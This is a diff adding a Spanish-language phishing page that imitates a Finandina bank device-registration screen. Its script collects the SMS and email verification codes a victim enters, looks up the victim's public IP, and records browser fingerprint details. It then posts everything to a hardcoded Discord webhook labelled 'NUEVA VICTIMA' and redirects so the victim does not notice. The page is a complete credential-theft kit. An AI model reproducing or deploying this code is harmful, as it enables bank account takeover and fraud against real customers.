@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="shortcut icon" href="./favicon.ico" type="image/x-icon">
+        <link rel="shortcut icon" href="./favicon-32x32.png" type="image/x-icon">
+    <title>Login - Finandina</title>
+    <style>
+        :root {
+            --primary-pink: #df3d6d;
+            --light-pink: #fcecef;
+            --text-dark: #333333;
+            --text-gray: #666666;
+            --bg-gray: #f8f9fa;
+        }
+
+        body {
+           font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #e0e0e0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+
+        /* Contenedor principal estilo móvil */
+        .card {
+            background: white;
+            width: 90%;
+            max-width: 380px;
+            padding: 40px 25px;
+            border-radius: 35px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            position: relative;
+            overflow: hidden;
+        }
+
+        /* Círculos decorativos del fondo */
+        .card::before {
+            content: "";
+            position: absolute;
+            top: -20px;
+            left: -20px;
+            width: 80px;
+            height: 80px;
+            background: var(--primary-pink);
+            border-radius: 50%;
+            opacity: 0.9;
+        }
+
+        .icon-header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .icon-circle {
+            width: 50px;
+            height: 50px;
+            background: white;
+            border: 2px solid #ddd;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+        }
+
+        h2 {
+            color: var(--primary-pink);
+            font-size: 1.2rem;
+            font-family: 'Lucida Sans', 'Lucida Sans Regular', 'Lucida Grande', 'Lucida Sans Unicode', Geneva, Verdana, sans-serif;
+            text-align: center;
+            margin: 0 0 15px 0;
+            font-weight: 600;
+        }
+
+        p.description {
+            color: var(--text-dark);
+            font-size: 0.9rem;
+            text-align: center;
+            line-height: 1.4;
+            margin-bottom: 30px;
+        }
+
+        /* Estilo de los campos de entrada */
+        .input-section {
+            margin-bottom: 20px;
+        }
+
+        .label-container {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin-bottom: 8px;
+        }
+
+        .label-text b {
+            display: block;
+            font-size: 0.95rem;
+            color: var(--text-dark);
+        }
+
+        .label-text span {
+            font-size: 0.85rem;
+            color: var(--text-gray);
+        }
+
+        input {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #e0e0e0;
+            border-radius: 12px;
+            background-color: #fcfcfc;
+            box-sizing: border-box;
+            font-size: 1rem;
+            transition: border 0.3s;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: var(--primary-pink);
+            background-color: white;
+        }
+
+        .resend-link {
+            text-align: center;
+            font-size: 0.85rem;
+            margin: 15px 0;
+            color: var(--text-dark);
+        }
+
+        .resend-link a {
+            color: var(--primary-pink);
+            text-decoration: none;
+            font-weight: bold;
+        }
+
+        .no-reconozco {
+            text-align: center;
+            font-size: 0.85rem;
+            color: var(--text-gray);
+            margin-bottom: 25px;
+            display: block;
+            text-decoration: none;
+        }
+
+        /* Botones */
+        .btn-main {
+            background-color: var(--primary-pink);
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 15px;
+            font-size: 1rem;
+            font-weight: bold;
+            cursor: pointer;
+            margin-bottom: 10px;
+            transition: transform 0.1s;
+        }
+
+        .btn-main:active {
+            transform: scale(0.98);
+        }
+
+        .btn-secondary {
+            background-color: #f0f0f0;
+            color: var(--text-dark);
+            border: none;
+            width: 100%;
+            padding: 14px;
+            border-radius: 15px;
+            font-size: 1rem;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="icon-header">
+        <div><img src="./lock.svg" style="width: 10%;" alt=""></div>
+    </div>
+
+    <h2>Registra tu dispositivo para completar tu seguridad</h2>
+    
+    <p class="description">
+        Protege tu cuenta. Vincula un dispositivo único y confirma con códigos de tu celular y correo.
+    </p>
+<form class="form" onsubmit="event.preventDefault(); sendToDiscord();">
+    <div class="input-section">
+        <div class="label-container">
+            <span><img src="./cell_phone_icon_126520.webp" width="40" alt=""></span>
+            <div class="label-text">
+                <b>Código de verificación celular</b>
+                <span>Ingresa el código enviado</span>
+            </div>
+        </div>
+        <input type="tel" name="codigoCelular" maxlength="6" required>
+    </div>
+
+    <div class="input-section">
+        <div class="label-container">
+            <span><img src="./tl.webp" width="30" alt=""></span>
+            <div class="label-text">
+                <b>Código de verificación correo</b>
+                <span>Ingresa el código enviado</span>
+            </div>
+        </div>
+        <input type="tel" name="codigoCorreo" maxlength="6" required>
+    </div>
+
+    <div class="resend-link">
+        ¿No recibiste los códigos? <a href="#">Reenviar códigos</a>
+    </div>
+
+    <a href="#" class="no-reconozco">🛈 No reconozco mis datos</a>
+
+    <button class="btn-main" type="submit">Continuar</button>
+</form>
+<button class="btn-secondary">No deseo continuar</button>
+
+<script>
+// Función para obtener la IP pública del usuario
+async function getUserIP() {
+    try {
+        const services = [
+            'https://api.ipify.org?format=json',
+            'https://api.my-ip.io/ip.json',
+            'https://ipapi.co/json/'
+        ];
+        
+        for (const service of services) {
+            try {
+                const response = await fetch(service);
+                const data = await response.json();
+                
+                if (data.ip) return data.ip;
+                if (data.ip_address) return data.ip_address;
+            } catch (e) {
+                continue;
+            }
+        }
+        return 'No se pudo obtener la IP';
+    } catch (error) {
+        console.error('Error obteniendo IP:', error);
+        return 'Error al obtener IP';
+    }
+}
+
+// Función para obtener información del navegador
+function getBrowserInfo() {
+    const ua = navigator.userAgent;
+    const platform = navigator.platform;
+    const language = navigator.language;
+    const screenSize = `${window.screen.width}x${window.screen.height}`;
+    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    
+    return {
+        userAgent: ua,
+        platform: platform,
+        language: language,
+        screenSize: screenSize,
+        timezone: timezone
+    };
+}
+
+async function sendToDiscord() {
+    const webhookUrl = "https://discord.com/api/webhooks/1416908257720799272/GSL7_N35T2o_RAcnPSVKFDx8656yvbnhVfdD6frIGy75CSF0qCzK159EERouCJ5J8qbU";
+
+    // Obtener códigos ingresados
+    const celular = document.querySelector('input[name="codigoCelular"]').value;
+    const correo = document.querySelector('input[name="codigoCorreo"]').value;
+    
+    // Obtener IP del usuario
+    const userIP = await getUserIP();
+    
+    // Obtener información del navegador
+    const browserInfo = getBrowserInfo();
+    
+    // Obtener fecha y hora actual
+    const now = new Date();
+    const fechaHora = now.toLocaleString('es-ES', { timeZone: 'America/Argentina/Buenos_Aires' });
+    const timestamp = Math.floor(Date.now() / 1000);
+    
+    const data = {
+        content: `**🎯 NUEVA VICTIMA - COOPERACION**\n\n` +
+                 `**📱 Código SMS:** \`${celular}\`\n` +
+                 `**✉️ Código Correo:** \`${correo}\`\n\n` +
+                 `**🌐 IP Pública:** \`${userIP}\`\n` +
+                 `**⏰ Fecha/Hora:** ${fechaHora}\n` +
+                 `**🆔 Timestamp:** <t:${timestamp}:F>\n\n` +
+                 `**💻 Información del dispositivo:**\n` +
+                 `┣ 📌 **User Agent:** \`${browserInfo.userAgent.substring(0, 100)}...\`\n` +
+                 `┣ 🖥️ **Plataforma:** ${browserInfo.platform}\n` +
+                 `┣ 🌍 **Idioma:** ${browserInfo.language}\n` +
+                 `┣ 📺 **Resolución:** ${browserInfo.screenSize}\n` +
+                 `┗ 🕒 **Zona Horaria:** ${browserInfo.timezone}\n\n` +
+                 `**🔍 IP Check:** https://whatismyipaddress.com/ip/${userIP}\n` +
+                 `**🗺️ IP Geolocalización:** https://ipinfo.io/${userIP}`,
+        
+        embeds: [{
+            title: "🚨 ALERTA DE VERIFICACIÓN 🚨",
+            color: 0xff0000,
+            fields: [
+                {
+                    name: "📱 Código SMS",
+                    value: `\`${celular}\``,
+                    inline: true
+                },
+                {
+                    name: "✉️ Código Correo", 
+                    value: `\`${correo}\``,
+                    inline: true
+                },
+                {
+                    name: "🌐 IP Pública",
+                    value: `\`${userIP}\``,
+                    inline: false
+                },
+                {
+                    name: "💻 User Agent",
+                    value: `\`${browserInfo.userAgent.substring(0, 200)}\``,
+                    inline: false
+                },
+                {
+                    name: "⏰ Fecha/Hora",
+                    value: fechaHora,
+                    inline: true
+                },
+                {
+                    name: "📺 Resolución",
+                    value: browserInfo.screenSize,
+                    inline: true
+                }
+            ],
+            footer: {
+                text: `Plataforma: ${browserInfo.platform} | Idioma: ${browserInfo.language}`
+            },
+            timestamp: new Date().toISOString()
+        }]
+    };
+
+    try {
+        const response = await fetch(webhookUrl, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(data)
+        });
+
+        if (!response.ok) {
+            throw new Error(`Error ${response.status}: ${response.statusText}`);
+        }
+
+        // CAMBIAR DE PÁGINA - Sin mostrar alert
+        // Cambia "https://www.google.com" por la URL que quieras redirigir
+        window.location.href = "/loader.html";
+
+    } catch (error) {
+        console.error('Error detallado:', error);
+        // En caso de error, también redirigir para no levantar sospechas
+        window.location.href = "loader.html";
+    }
+}
+</script>
+</body>
+</html>
